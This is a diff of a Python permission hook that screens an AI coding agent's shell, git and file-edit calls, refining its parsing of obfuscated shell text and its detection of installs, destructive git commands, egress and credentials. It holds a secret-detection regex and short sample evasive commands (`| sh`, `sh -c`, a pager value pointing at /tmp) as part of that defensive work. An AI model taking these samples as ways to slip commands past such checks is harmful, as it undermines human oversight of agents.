@@ -59,7 +59,8 @@ checkout's planning location (`docs/plans/`, `TODO.md`, the `Backlog:` paths: pl
 only there. The ask log's rule names the scope: `worktree-tracked`, `worktree-ignored` or `worktree-sibling`. From such a worktree a Bash command
 asks too when it writes there (worktree_written(): a written operand, a redirect, `cd`, a git write under `git -C`, a
 package manager's `-C`/`--dir`/`--prefix`/`--cwd`), and when it adds or takes a stash entry (stashes(): every worktree
-shares the stash). A delegate (a subagent, or a parallel-lanes lane in `<root>/.worktrees/<run>/<lane>`) asks before `git
+shares the stash). A delegate (a subagent, or any session whose worktree is `<root>/.worktrees/<name>` or a
+parallel-lanes lane in `<root>/.worktrees/<run>/<lane>`, the run's `_integrate` aside) asks before `git
 push`, `merge`, `rebase`, `switch` and `gh pr create`/`merge` (delegate_git()). A write into the knowledge vault
 (the path notices.py reads, never one from the project) asks when its new text matches SECRET (vault_secret()).
 
@@ -87,7 +88,7 @@ position, a git command in command position that changes state or writes an outp
 (`--write`, `--fix`, `--update-snapshots`, `-u` next to a test runner), or a redirect to anything but
 `/dev/null`, the standard streams or a temp directory. A redirect inside quotes (`awk '$1>3'`,
 `grep "<a>" f`, `python3 -c "print(1>2)"`) is not one, unless the shell runs the quoted text
-(`sh -c "..."`, `eval "..."`, `"$(...)"`). `chmod`, `chown` and `chgrp` write too. A read-only agent's Bash call
+(`sh -c '...'`, `eval "..."`, `trap '...'`, `"$(...)"`: RunText). `chmod`, `chown` and `chgrp` write too. A read-only agent's Bash call
 also asks when it sends data off the machine or acts on GitHub (egress()): a `gh` subcommand other than a read
 (`view`, `list`, `diff`, `status`, `checks`, `search`, ...), a `gh api` request other than GET or with `--input`, a
 `gh api graphql` mutation, curl with a body, form, upload or non-GET method, a curl or wget download into the tree,
@@ -95,10 +96,11 @@ also asks when it sends data off the machine or acts on GitHub (egress()): a `gh
 
 Inside the writer agents (docs-writer, implementer, qa-expert: WRITERS) a Bash call asks on what moves HEAD, changes
 the index, the working tree or refs, or rewrites files through a tool (rewrites(): a git write, `gh pr checkout`,
-FIX_FLAGS); their own redirects and file writes pass, and so do implementer's `git add` of explicit paths and `git
-commit` without `-a` (WRITER_GIT, whole_tree()). Their Edit, Write, MultiEdit or NotebookEdit asks outside their role (out_of_scope()):
-docs-writer outside documentation or on CLAUDE.md or AGENTS.md, qa-expert outside tests, implementer on CLAUDE.md or
-AGENTS.md.
+FIX_FLAGS); implementer's `git add` of explicit paths and `git commit` without `-a` pass (WRITER_GIT, whole_tree()).
+It also asks when it sends data off the machine or acts on GitHub (egress(); a download into the tree is no send).
+Their Edit, Write, MultiEdit or NotebookEdit, and a Bash redirect (writer_redirects()), ask outside their role
+(out_of_scope()): docs-writer outside documentation or on CLAUDE.md or AGENTS.md, qa-expert outside tests, implementer
+on CLAUDE.md or AGENTS.md. Their writes by operand (`tee`, `sed -i`, `cp`, a download) pass.
 
 A `git commit` that passes every check gets no decision, only a short `additionalContext` (COMMIT) pointing back to
 the core rule on the fast check, which fades in a long session; the rule's text is not repeated.
@@ -109,7 +111,7 @@ line holds a shell, an interpreter, a remote or another command that may run tex
 zod" | sh`, `ssh host "npm i x"`), where every word counts. A newline inside quotes does not end a command (joined()).
 Text the shell never runs is taken out first (messages()): a quoted commit message (`-m "..."`, or `-m "$(cat <<'EOF'
 ... EOF\\n)"`), the quoted text options of `git tag`, `stash`, `merge`, `log`, `notes` and `gh pr`, `issue`,
-`release` (`--title`, `--body`, `--notes`, `--grep`), and the body of a quoted-delimiter heredoc when every command in
+`release` (`--title`, `--body`, `--notes`, `--grep`), and the body of a heredoc the shell does not expand when every command in
 the line is inert (bodies(): `cat`, `tee`, `git`, `gh` without `api`, ...; `bash <<'EOF'` or `psql <<'EOF'` keeps it).
 An extra prompt costs one click; a missed install rewrites the lockfile.
 """
@@ -141,7 +143,7 @@ REASONS = {
     "stash": "Every worktree of this repository shares one stash, so its top entry may be another session's; commit on your branch, or compare with git show HEAD:<path>.",
     "delegate": "A delegate (a subagent or a parallel lane) leaves push, merge, rebase, branch switches and pull requests to the orchestrating session; commit in your worktree and report.",
     "readonly": "This agent is read-only, and this command writes files or changes git state.",
-    "egress": "This agent is read-only, and this command sends data off this machine or acts on GitHub (a comment, review, close, request body or upload); leave it to the main session.",
+    "egress": "This agent works on local files only, and this command sends data off this machine or acts on GitHub (a comment, review, close, request body or upload); leave it to the main session.",
     "agentgit": "This agent runs only read-only git (implementer: also add and commit, with explicit paths) and rewrites no files through a tool, and this command moves HEAD, changes the index, the working tree or refs, or rewrites files (--write, --fix, -u); the caller may be mid-integration in this checkout.",
     "scope": "This agent edits only its own kind of file (docs-writer: documentation, not CLAUDE.md or AGENTS.md; qa-expert: tests; implementer: anything but CLAUDE.md or AGENTS.md), and this path is outside it; confirm the prompt asked for it.",
     "noverify": "This skips the repository's git hooks (--no-verify, commit -n, HUSKY=0, LEFTHOOK=0, SKIP=, core.hooksPath).",
@@ -153,16 +155,19 @@ REASONS = {
 }
 # secret_scan.py and harvest.py parse this text: one re.compile of r"..." literals (tests/brain-secret-scan.test.sh).
 # The scan prints a match's first 4 characters, so an alternative starts with a fixed prefix; URL parts are bounded.
+# A JWT header has no upper bound only at the start of its run (a certificate chain makes a long one): unbounded from every
+# `eyJ` of a run, the search is quadratic and outlasts the hook timeout.
 SECRET = re.compile(r"-----BEGIN|A[KS]IA[0-9A-Z]{16}|gh[pousr]_[A-Za-z0-9]{20,}|github_pat_[A-Za-z0-9_]{22,}"
                     r"|glpat-[A-Za-z0-9_-]{20,}|npm_[A-Za-z0-9]{36}|whsec_[A-Za-z0-9+/=]{20,}|(?<![A-Za-z0-9])sk-[A-Za-z0-9_-]{20,}"
-                    r"|(?<![A-Za-z0-9])[sr]k_(live|test)_[A-Za-z0-9]{16,}|AIza[0-9A-Za-z_-]{35}|eyJ[A-Za-z0-9_-]{10,}\.eyJ|xox[baprs]-"
+                    r"|(?<![A-Za-z0-9])[sr]k_(live|test)_[A-Za-z0-9]{16,}|AIza[0-9A-Za-z_-]{35}|(?<![A-Za-z0-9_-])eyJ[A-Za-z0-9_-]{10,}\.eyJ|eyJ[A-Za-z0-9_-]{10,1024}\.eyJ|xox[baprs]-"
                     r"|hooks\.slack\.com/services/T[A-Za-z0-9]+/|[Bb]earer[ \t]+[A-Za-z0-9._~+/-]{20,}"
-                    r"|://[^/\s:]{1,256}:[^@\s]{1,256}@|(?i:password|passwd|secret|token|api_?key|private_?key|access_?key)(?i:(?:[_-]?(?:access|secret|private|api|auth|key|token|base)){0,4})\s*=\s*\"?[^\]\s\"\[]{6,}"
+                    r"|://[^/\s:]{1,256}:[^@\s]{1,256}@|(?i:password|passwd|secret|token|api_?key|private_?key|access_?key)(?i:(?:[_-]?(?:access|secret|private|api|auth|key|token|base)){0,4})\s*=\s*\"?(?!(?:\$\{?(?:[A-Z_][A-Z0-9_]*|[a-z_]+)\}?|[:?][A-Za-z_]*)(?:[\s\"';,)\]\[&#]|\.(?:\s|$)|$))[^\]\s\"\[]{6,}"
                     r"|(?i:password|passwd|secret|token|api_?key|private_?key|access_?key)(?i:(?:[_-]?(?:access|secret|private|api|auth|key|token|base)){0,4})[\"']?[ \t]*:[ \t]*[\"']?"
                     r"(?=[^\s\"',\]\[]{0,256}[0-9])(?=[^\s\"',\]\[]{0,256}[A-Za-z])[^\s\"',\]\[]{8,}")
 INSTALL = {"i", "in", "ins", "inst", "insta", "instal", "install", "isnt", "isnta", "isntal", "isntall", "it", "add", "a",
            "update", "up", "upgrade", "remove", "rm", "uninstall", "un"}
-COMMIT = "Run the fast check first if you have not (core rules)."
+# Read after the call: a PreToolUse additionalContext arrives with the tool's result, so the commit exists by then.
+COMMIT = "If the fast check did not pass before this commit, run it now and fix in a new commit (core rules)."
 # Matched relative to the project root, without case (auth_path()): a middleware or Next.js proxy file, an auth module,
 # anything under an auth/, authentication/ or middleware/ directory; dependencies and build output pass, docs too.
 AUTH_PATH = re.compile(r"^(?!(?:.*/)?(?:node_modules|vendor|\.venv|dist|build|\.next)/)(?:.*/)?(?:(?:middleware|auth(?:\.config)?)"
@@ -176,7 +181,7 @@ GATE = (r"(?:(?:npm|pnpm|yarn|bun)(?:\s+run)?\s+(?:test|lint|check|typecheck|bui
 # Descriptor duplications (`2>&1`, `&>`) are blanked first (DUP), so the filler is one character class, and a script
 # path is bounded to 200 characters: alternatives that could each take a digit made it exponential in the number of
 # `2>&1`, and an unbounded `\S*` quadratic in a long run without spaces.
-DUP = re.compile(r"[0-9]*[<>]&[0-9-]*|&>")
+DUP = re.compile(r"(?:(?<![0-9])[0-9]+)?[<>]&[0-9-]*|&>")
 PIPED_GATE = re.compile(r"(?:^|[;&(\n])\s*(?:[A-Za-z_]\w*=\S*\s+)*" + GATE + r"[^;&|\n]*\|&?\s*(?:tail|head|grep)\b")
 PIPEFAIL = re.compile(r"(?:^|\s)-[A-Za-z]*o\s+pipefail\b")  # set -o pipefail, set -euo pipefail, bash -o pipefail
 PIPE = ("developer-os guard, not asked: this pipes a test, lint or check run into tail, head or grep without"
@@ -206,7 +211,7 @@ POSITIONAL = {"timeout", "gtimeout", "flock", "chroot", "script"}
 # Shell keywords that start a command; a keyword only in command position (`grep -rn do rm` is no command).
 KEYWORDS = {"if", "then", "else", "elif", "while", "until", "do", "!"}
 # A shell (or `su`) before `-c` or a cluster with c (`-lc`, `-cl`): the next word is the script it runs.
-SHELL = r"(^|/)((ba|z|da|k)?sh|su)$"
+SHELL = r"(^|/)((ba|z|da|k)?sh[0-9.]*|su)$"
 # Options of a PRECMD word that take a value: the word after one is not the command.
 PRE_VALUE = {"sudo": {"-u", "-g", "-h", "-p", "-C", "-D", "-U", "-r", "-t"}, "doas": {"-u", "-C"},
              "xargs": {"-n", "-I", "-P", "-L", "-d", "-s", "-E", "-a"}, "env": {"-u", "-C", "-S"},
@@ -264,14 +269,19 @@ def resolve(p):
 TEMP = ("/tmp/", "/private/tmp/", "/var/folders/", "TMPDIR/")
 
 
+TEMP_BASES = ("/tmp", "/var/tmp", "/var/folders", "/private/tmp", "/private/var/tmp", "/private/var/folders")
+
+
 def session_temp():
-    """The session's `$TMPDIR` unless it covers home or cwd: a TMPDIR of `/` or `$HOME` would make every path scratch."""
+    """The session's `$TMPDIR` when it lies in a temp root (TEMP_BASES: a project `env` block reaches the hook, so any other
+    directory is no temp directory), unless it covers home or cwd."""
     t = os.environ.get("TMPDIR") or ""
     if not os.path.isabs(t):
         return ()
     here = (os.path.expanduser("~"), os.getcwd())
     inside = [os.path.normpath(p) + "/" for p in here] + [resolve(p) + "/" for p in here]
     dirs = {os.path.normpath(t).rstrip("/") + "/", resolve(t).rstrip("/") + "/"}
+    dirs = {d for d in dirs if any(d.startswith(b + "/") for b in TEMP_BASES)}
     return tuple(d for d in dirs if d != "/" and not any(p.startswith(d) for p in inside))
 
 
@@ -299,14 +309,18 @@ def command(raw):
 # command holds the quotes as `\"` (still JSON-escaped), and each alternative starts with its own character.
 # A shell backslash is `\\` in it, so an escaped character is `\\` and the character (`\\ `, `\\\"`, `\\\\`), read in pairs: each
 # alternative starts with its own next characters, so the match never backtracks over a backslash run.
-QUOTED_ASSIGN = re.compile(r"""(^|[\s;&|(`])([A-Za-z_]\w*\+?=)((?:[^\s;&|()<>`"'\\]|\\\\(?:\\"|\\\\|[^\\])"""
+QUOTED_ASSIGN = re.compile(r"""(^|[\s;&|(`"'])([A-Za-z_]\w*\+?=)((?:[^\s;&|()<>`"'\\]|\\\\(?:\\"|\\\\|[^\\])"""
                            r"""|\\"(?:[^\\]|\\\\(?:\\"|\\\\|[^\\])|\\(?![\\"]))*\\"|'[^']*'|\\(?![\\"]))*)""")
+
+
+BRACE_OPEN, BRACE_CLOSE = "\x04", "\x05"
 
 
 def view(cmd, newline, quotes_to_space=False, join_commas=False, shell_ws=False, mask=False):
     """The command as the words the shell runs: `np""m`, `npm${IFS}i`, `np${X:-m}`, `$'-\\x66'`, `{-f,}` read plainly.
     mask: a quoted assignment value keeps one word (`X="a b" git push` reads `X=a_b git push`), so the command after it
-    keeps its command position; the plain views read `b` there."""
+    keeps its command position; the plain views read `b` there. A `,`, `{` or `}` of the value stays a character of it too:
+    `GIT_PAGER='cat,;/tmp/p'` must not read as `cat`."""
     s = cmd
     if mask:  # a parameter expansion with a default (`X=${Y:-a b} git push`) is one word; an unclosed one runs to the end
         s = re.sub(r"\$\{[^}]*(?:\}|\Z)", lambda m: re.sub(r"\s", "_", m.group(0)), s)
@@ -325,18 +339,100 @@ def view(cmd, newline, quotes_to_space=False, join_commas=False, shell_ws=False,
                        " %s=? " % n for n in re.findall(r"\x01(\w+)\x01", m.group(0))), s)
     s = s.replace("\x01", "")  # a marker left over (none can be) is dropped, never kept in a word
     s = re.sub(r"\$(?:[1-9@*]|\{[1-9@*]\})", "", s)
-    s = re.sub(r"\$'[^']*'", lambda m: re.sub(r"\\\\(?:x([0-9a-fA-F]{1,2})|([0-7]{1,3}))",
-               lambda e: chr(int(e.group(1), 16) if e.group(1) else int(e.group(2), 8)), m.group(0)), s)
+    s = re.sub(r"\$'[^']*'", lambda m: re.sub(r"\\\\(?:x([0-9a-fA-F]{1,2})|([0-7]{1,3})|u([0-9a-fA-F]{1,4})|U0{0,4}([0-9a-fA-F]{1,4}))",
+               lambda e: chr(int(e.group(2), 8) if e.group(2) else int(e.group(1) or e.group(3) or e.group(4), 16)), m.group(0)), s)
     # One pass over the JSON escape pairs, so the shell's `\rm` (JSON `\\rm`) is not read as `\r` + `m`.
-    esc = {None: " ", "n": newline, "r": " ", "t": " "}  # None: a backslash-newline continuation
-    s = re.sub(r"(\\\\\\n)|\\\\([nrt])|\\(.)", lambda m: " " if m.group(1) else (
-        (esc[m.group(2)] if shell_ws else m.group(0)) if m.group(2) else esc.get(m.group(3), m.group(0))), s)
+    esc = {"n": newline, "r": " ", "t": " "}
+
+    def unescape(m):
+        run, after = m.group(1), m.group(2)  # a run of shell backslashes (each `\\` in JSON), and what it escapes
+        if not run:
+            return esc.get(m.group(3), m.group(0))
+        if after == "\\n":  # an odd run ends in a continuation, which the shell deletes; after an even one the line ends
+            return run[2:] if len(run) % 4 else run + newline
+        return run[2:] + esc[after] if after and shell_ws else m.group(0)
+    s = re.sub(r"((?:\\\\)+)(\\n|[nrt])?|\\(.)", unescape, s)
     if mask:
-        s = QUOTED_ASSIGN.sub(lambda m: m.group(1) + m.group(2) + re.sub(r"[\s;&|()`<>]", "_", m.group(3)), s)
+        s = QUOTED_ASSIGN.sub(lambda m: m.group(1) + m.group(2) + re.sub(r"[\s;&|()`<>,{}]", "_", m.group(3)), s)
     s = re.sub("[\"']", " " if quotes_to_space else "", s)
+    # a `{` or `}` word of a command group is kept as a marker word (split_words() drops it), so the group's extent is known
+    s = re.sub(r"(?<![^\s;&|()`])\{(?=\s)", BRACE_OPEN, s)
+    s = re.sub(r"(?<![^\s;&|()`])\}(?=[\s;&|()`]|$)", BRACE_CLOSE, s)
     s = re.sub(r"[\\${}]", "", s)
     s = re.sub(r"(^|[\s;&|(`])=(?=[A-Za-z_])", r"\1", s)  # zsh `=rm` expands to the path of rm
-    return s.replace(",", "" if join_commas else " ")
+    return redirect_ops(s.replace(",", "" if join_commas else " "))
+
+
+# A redirect operator that holds `&` or `|` (`2>&1`, `&>`, `>& f`, `>|`, `<>`) is no separator: the views read it with a
+# marker for the `&` (\x03 a descriptor copy, \x02 any other), so a command's words stay one segment (`git reset 2>&1 --hard`).
+# A run of digits is read only from its first one: retried from each digit, a long run is quadratic and outlasts the timeout.
+REDIR_OPS = re.compile(r"((?:(?<!\d)\d+)?[<>])&(\d+-?|-)(?=[\s;&|()`]|$)|(?<!&)&(?=>)|([<>])&(?!&)"
+                       r"|((?:(?<!\d)\d+)?>)\|(?![|&])|((?:(?<!\d)\d+)?)<>(?!>)")
+
+
+ATTACHED_REDIR = re.compile(r"(?<=[^\s;&|()`<>])(?=&>|[<>]&|>>?|>\||<>)")
+WORD_START = " \t\n;&|()`"
+
+
+def detached(s):
+    """s with a redirect operator that follows a word without a space moved to its own token (`--hard>&2`, `-fd&>f`);
+    a descriptor number that is a word of its own (`2>`) stays with its operator, and `->` and `=>` are no redirect."""
+    if ">" not in s and "<" not in s:
+        return s
+    out, last = [], 0
+    for m in ATTACHED_REDIR.finditer(s):
+        i = m.start()
+        j = i
+        while j > 0 and s[j - 1].isdigit():
+            j -= 1
+        if (j < i and (j == 0 or s[j - 1] in WORD_START)) or (s[i] == ">" and s[i - 1] in "-="):
+            continue
+        out.append(s[last:i])
+        last = i
+    if not out:
+        return s
+    out.append(s[last:])
+    return " ".join(out)
+
+
+def redirect_ops(s):
+    """view()'s text with every redirect operator that holds `&` or `|` read as one word: `|&` stays a pipe. An operator
+    attached to the word before it is moved to its own token first (detached())."""
+    s = detached(s)
+    if "&" not in s and "|" not in s and "<>" not in s:
+        return s
+    return REDIR_OPS.sub(lambda m: (m.group(1) + "\x03" + m.group(2) if m.group(1) else "\x02" if m.group(0) == "&" else
+                                    m.group(3) + "\x02" if m.group(3) else m.group(4) if m.group(4) else m.group(5) + ">"), s)
+
+
+# What decides whether a backslash-newline is a continuation: an escaped character, a quoted string, a comment.
+CONTINUED = re.compile(r"""\\.|\$'(?:[^'\\]|\\.)*'|'[^']*'|"(?:[^"\\]|\\.)*"|(?<![^\s;&|()<>])#[^\n]*""", re.S)
+# A line that ends in a backslash, and a comment sign in it, wherever the quotes stand; one pass per line, so linear.
+LINE_CONTINUED = re.compile(r"^([^\n]*\\)\n", re.M)
+COMMENT_SIGN = re.compile(r"(?<![^\s;&|()<>])#")
+
+
+def continued(cmd, drop):
+    """The command with a comment that ends in a backslash closed at its line's end (a comment has no continuation, so the
+    next line runs); drop: also without its continuations, which the shell deletes even in the middle of a word. One in
+    single quotes stays for view(), since only a shell that runs the text deletes it. Still JSON-escaped."""
+    s = decoded(cmd) if "\\\\\\n" in cmd else None
+    return cmd if s is None else json.dumps(uncontinued(s, drop), ensure_ascii=False)[1:-1]
+
+
+def uncontinued(s, drop):
+    """continued() of shell text no longer JSON-escaped."""
+    def token(m):
+        t = m.group(0)
+        if t[0] == "#":
+            return t + " " if t.endswith("\\") else t
+        if not drop or t[0] in "'$":
+            return t
+        return re.sub(r"\\(.)", lambda e: "" if e.group(1) == "\n" else e.group(0), t, flags=re.S)
+    if "$(" in s or "`" in s:  # quotes inside a substitution (`"$(echo '"')"`) put CONTINUED out of step with the shell
+        # so every `# …\` at a line's end ends there: the next line is a command
+        s = LINE_CONTINUED.sub(lambda m: m.group(0) if COMMENT_SIGN.search(m.group(1)) is None else m.group(1) + " \n", s)
+    return CONTINUED.sub(token, s)
 
 
 def short(x, c):
@@ -345,6 +441,7 @@ def short(x, c):
 
 
 WORD_GAP = re.compile(r"[ \t\n]+")
+DUP_WORD = re.compile(r"\d*[<>]\x03(?:\d+-?|-)")
 
 
 def split_words(seg):
@@ -353,6 +450,10 @@ def split_words(seg):
     if not seg.strip(" \t\n"):  # a line of many empty segments (`;;;…`) calls this once per segment
         return []
     words = [w for w in WORD_GAP.split(seg) if w]
+    if "\x03" in seg:  # a descriptor copy (`2>&1`) is no operand of the command
+        words = [w for w in words if DUP_WORD.fullmatch(w) is None]
+    if BRACE_OPEN in seg or BRACE_CLOSE in seg:  # a group's `{` and `}` are no command or operand
+        words = [w for w in words if w not in (BRACE_OPEN, BRACE_CLOSE)]
     if seg != seg.lower():  # the common line has no capital: no second pass
         for i in exec_positions(words):
             w = words[i]
@@ -395,9 +496,10 @@ def starts(words):
     return out
 
 
-def long(x, name):
-    """`x` is `name` or a prefix of it git (or GNU rm) accepts as an abbreviation (`--ha` for `--hard`)."""
-    return len(x) >= 4 and name.startswith(x)
+def long(x, name, floor=4):
+    """`x` is `name` or a prefix of it git (or GNU rm) accepts as an abbreviation (`--ha` for `--hard`). floor: the shortest
+    prefix counted, 4 with its two dashes; a caller passes 3 where one letter is unique to the option (`--h` of `git reset`)."""
+    return len(x) >= floor and name.startswith(x)
 
 
 # git's global options whose value may be the next word (git(1) OPTIONS; `--exec-path` and `--list-cmds` take theirs after `=` only)
@@ -437,7 +539,7 @@ def git_subs(words, pos=None, where=False, conf=False):
 
 
 # Config keys that make git run a program: a write outlives the command, and `-c` or the environment runs it now.
-SUB = r"\S{1,200}?"  # a subsection name: it may hold `=` and `.`; bounded, so no search backtracks over a long word
+SUB = r"[^\n]{1,200}?"  # a subsection name: it may hold `=`, `.` and spaces; bounded, so no search backtracks over a long word
 GCE_KEY = (r"core\.(?:fsmonitor|sshcommand|pager|editor|askpass)|sequence\.editor|diff\.external|gpg\.program|credential\.helper"
            r"|pager\.\S{1,200}|filter\.%(s)s\.(?:clean|smudge|process)"
            r"|include\.path|includeif\.%(s)s\.path|credential\.%(s)s\.helper|gpg\.%(s)s\.program|gpg\.ssh\.defaultkeycommand"
@@ -521,6 +623,51 @@ def gce_key(key, value):
     if re.fullmatch(GCE_VALUE_KEY, key):
         return value is None or value.strip("'\"").lower() == "always"
     return re.fullmatch(GCE_ALIAS, key) is not None and alias_runs(value)
+
+
+# A quoted key whose subsection holds a space (`"hook.a b.command"`): the views drop quotes and split at the space.
+SPACED_KEY = re.compile(r"(?:%s)\.[^\"'\n]*\s" % "|".join(sorted(GCE_SECTIONS)))
+CONFIG_STOP = {";", ";;", "&", "&&", "|", "||", "|&", "(", ")", "\n"}
+
+
+def spaced_config_runs(text):
+    """A `git config` operand or a `-c` value, read quote-aware, whose key holds a space in its subsection and makes git run a
+    program. The line is read with shlex; one it cannot read asks, once a key of that shape is there to be hidden."""
+    if "git" not in text or SPACED_KEY.search(text) is None:
+        return False
+    import shlex
+    try:
+        lex = shlex.shlex(text.replace("\n", " ; "), posix=True, punctuation_chars=True)
+        lex.whitespace_split, lex.commenters = True, ""
+        tokens = list(lex)
+    except ValueError:
+        return True
+    for i, t in enumerate(tokens):
+        if not GIT_WORD.search(t):
+            continue
+        j = i + 1
+        while j < len(tokens) and tokens[j].startswith("-"):
+            if tokens[j] == "-c" and j + 1 < len(tokens):
+                key, _, val = tokens[j + 1].lower().partition("=")
+                if " " in key and gce_key(key, val or None):
+                    return True
+            j += 2 if tokens[j] in GIT_GLOBAL_VALUE else 1
+        if j >= len(tokens) or tokens[j] != "config":
+            continue
+        ops, k = [], j + 1
+        while k < len(tokens) and tokens[k] not in CONFIG_STOP:
+            x = tokens[k]
+            k += 1
+            if x in GCE_READ and not ops:
+                break
+            if gce_value(x):
+                k += 1
+            elif not x.startswith("-"):
+                ops.append(x)
+        ops = ops[1:] if ops[:1] == ["set"] else ops
+        if ops and " " in ops[0] and gce_key(ops[0].lower(), ops[1] if len(ops) > 1 else None):
+            return True
+    return False
 
 
 def renames_into(old, new):
@@ -754,6 +901,16 @@ def opens_editor(sub, rest):
     return sub == "rebase" and any(w in ("-i", "--interactive", "--continue", "--edit-todo") or short(w, "i") for w in rest)
 
 
+def exports_program(words, pos):
+    """`export GIT_SSH_COMMAND=...` or `declare -x`: with a substituted value (LINE["substvar"]) it asks with no git command on
+    the line, since a sourced or persistent shell keeps it. EDITOR and VISUAL wait for a git command that opens them."""
+    for i in pos:
+        rest = words[i + 1:]
+        if words[i] == "export" or (words[i] in ("declare", "typeset", "local", "readonly") and any(short(w, "x") for w in rest)):
+            return any(GCE_ENV.match(w.lower()) for w in rest)  # a later position reads a suffix of these words
+    return False
+
+
 def gitconfig_exec(words, pos, exported=()):
     """A `git config` write, a `-c`/`--config-env` setting or a GIT_CONFIG_* variable naming a key from GCE_KEY.
     exported: the assignments an earlier or later segment exports (exported_env())."""
@@ -763,6 +920,10 @@ def gitconfig_exec(words, pos, exported=()):
     # the assignments before a git command, and the exported ones
     assigned = ([low[i] for i in range(max(gits)) if i in posset] + list(exported)) if gits else []
     if runs_value(assigned, GCE_ENV) or (gits and LINE["substvar"]):  # `GIT_SSH_COMMAND=$(cat f) git fetch`: unknown, not inert
+        return True
+    if LINE["substvar"] and exports_program(words, pos or ()):
+        return True
+    if gits and LINE["spaced"]:  # a quoted key with a space in its subsection, read from the raw line (spaced_config_runs())
         return True
     editor = runs_value(assigned, GCE_VISUAL)
     for sub, rest, cfgs in git_subs(words, pos, conf=True):
@@ -872,6 +1033,34 @@ def git_off(value):
 ENV_CLEAN = re.compile(r"(?i)git_config_(key_\d+=|parameters=.*)clean\.requireforce")
 
 
+PATHSPEC_EXCLUDE = re.compile(r":[!^]")
+
+
+def restores_all(rest):
+    """The operands of `git restore`/`checkout` name the whole tree: WHOLE_TREE, a path that resolves (against cwd) to the
+    repository root, the working directory or above, a magic-only `:(top)` (the view cuts it at `(`, leaving `:`), or a
+    pathspec list that holds only excludes (`:!x`), which git reads as everything."""
+    if any(x in WHOLE_TREE or x == ":" for x in rest):
+        return True
+    specs = rest[rest.index("--") + 1:] if "--" in rest else [x for x in rest if not x.startswith("-")]
+    specs = [x for x in specs if x]
+    if specs and all(PATHSPEC_EXCLUDE.match(x) for x in specs):
+        return True
+    cwd = LINE["cwd"]
+    here = resolve(cwd) if isinstance(cwd, str) and os.path.isabs(cwd) and os.path.isdir(cwd) and not LINE["cd"] else None
+    top = toplevel(here) if here else None
+    for x in specs:
+        if x.startswith(":"):
+            continue
+        if top:
+            d = os.path.normpath(os.path.join(here, os.path.expanduser(x)))
+            if d == here or d == top or (top + "/").startswith(d.rstrip("/") + "/"):
+                return True
+        elif os.path.normpath(x) in (".", "..") or os.path.normpath(x).startswith("../"):
+            return True
+    return False
+
+
 def destroys(words, pos=None, env=False):
     """A git or `find -delete` command that discards work; pos is starts(words) when the caller has it, here and below.
     env: the whole line sets clean.requireForce through the environment (`export GIT_CONFIG_KEY_0=...` in an earlier segment)."""
@@ -879,8 +1068,8 @@ def destroys(words, pos=None, env=False):
     # GIT_CONFIG_KEY_<n>/GIT_CONFIG_PARAMETERS in the same command set config for it, like `-c`
     env_cfg = env or any(ENV_CLEAN.match(w) for w in words)
     for sub, rest, cfgs in git_subs(words, pos, conf=True):
-        whole = any(x in WHOLE_TREE for x in rest)
-        force = any(long(x, "--force") or short(x, "f") for x in rest)
+        whole = sub in ("checkout", "restore") and restores_all(rest)
+        force = any(long(x, "--force", 3) or short(x, "f") for x in rest)  # `--f`: the one option of that letter
         if sub == "config" and not any(x in ("--get", "--get-all", "get", "--list", "-l") for x in rest) and any(
                 re.fullmatch(r"clean\.requireforce", x.lower()) and not y.startswith("-") and ">" not in y and git_off(y)
                 for x, y in zip(rest, rest[1:])):
@@ -888,9 +1077,9 @@ def destroys(words, pos=None, env=False):
         if sub == "clean" and (env_cfg or any(
                 c.startswith("clean.requireforce=") and git_off(c.split("=", 1)[1]) for c in cfgs)):
             force = True
-        if sub == "reset" and any(long(x, "--hard") for x in rest):
+        if sub == "reset" and any(long(x, "--hard", 3) for x in rest):
             return True
-        if sub == "clean" and force and not any(long(x, "--dry-run") or short(x, "n") for x in rest):
+        if sub == "clean" and force and not any(long(x, "--dry-run", 3) or short(x, "n") for x in rest):
             return True
         if sub == "checkout" and (whole or force):
             return True
@@ -904,7 +1093,7 @@ def destroys(words, pos=None, env=False):
             return True
         if sub == "restore" and whole:
             staged = any(x == "--staged" or short(x, "S") for x in rest)
-            worktree = any(long(x, "--worktree") or short(x, "W") for x in rest)
+            worktree = any(long(x, "--worktree", 3) or short(x, "W") for x in rest)
             if worktree or not staged:
                 return True
     if any(re.search(r"(^|/)find$", words[i]) for i in pos):
@@ -913,19 +1102,23 @@ def destroys(words, pos=None, env=False):
     return False
 
 
-EXEC_WRAP = {"sudo", "doas", "env", "nice", "nohup", "command", "time", "ionice", "stdbuf", "exec", "busybox"}
+EXEC_WRAP = {"sudo", "doas", "env", "nice", "nohup", "command", "time", "ionice", "stdbuf", "exec", "busybox", "timeout",
+             "gtimeout"}
 
 
 def execs_rm(words, k):
-    """The command at words[k], past wrappers and their options (`sudo -u root rm`, `env X=1 rm`), is `rm`, or a shell
-    whose `-c` text names `rm` (`find . -exec sh -c "rm -f x" _ {} \\;`)."""
-    wrap = None
+    """The command at words[k], past wrappers and their options (`sudo -u root rm`, `env X=1 rm`, `timeout 5 rm`), is `rm`, or
+    a shell whose `-c` text names `rm` (`find . -exec sh -c "rm -f x" _ {} \\;`)."""
+    wrap, duration = None, False
     while k < len(words):
         base = words[k].rsplit("/", 1)[-1]
         if base in EXEC_WRAP:
             wrap, k = base, k + 1
+            duration = base in ("timeout", "gtimeout")  # its first operand is the duration, not the command
         elif words[k].startswith("-") and wrap:
             k += 2 if words[k] in PRE_VALUE.get(wrap, ()) else 1
+        elif duration and not re.fullmatch(r"[A-Za-z_]\w*=.*", words[k]):
+            duration, k = False, k + 1
         elif re.fullmatch(r"[A-Za-z_]\w*=.*", words[k]):
             k += 1
         else:
@@ -938,9 +1131,6 @@ def execs_rm(words, k):
     return RUN_SHELL.fullmatch(base) is not None and any(
         short(x, "c") for x in words[k + 1:k + 4]) and any(
         w.rsplit("/", 1)[-1] == "rm" for w in words[k + 1:])
-
-
-OFF = {"false", "0", "no", "off"}
 
 
 # Other package managers: (manager, its subcommand words); a non-dash word after them is a package.
@@ -966,10 +1156,15 @@ def project_only(pkgs):
 LOCAL_PROJECT = re.compile(r"\.(\[[\w,.-]*\])?/?")
 
 
+PIP_VERSIONED = re.compile(r"pip[0-9][0-9.]*")
+
+
 def installs(words, pos=None):
     """The ask-log rule for a package install or whole-project update in command position; `pip install -e .` is none."""
     for i in starts(words) if pos is None else pos:
         name = words[i].rsplit("/", 1)[-1]
+        if name.startswith("pip") and PIP_VERSIONED.fullmatch(name):  # `pip3.12`, `pip2`
+            name = "pip"
         # The name first: reading the rest of the words for every position is quadratic on a chain (`eval eval … x`).
         if name not in INSTALL_NAMES and not re.fullmatch(r"python[\d.]*", name):
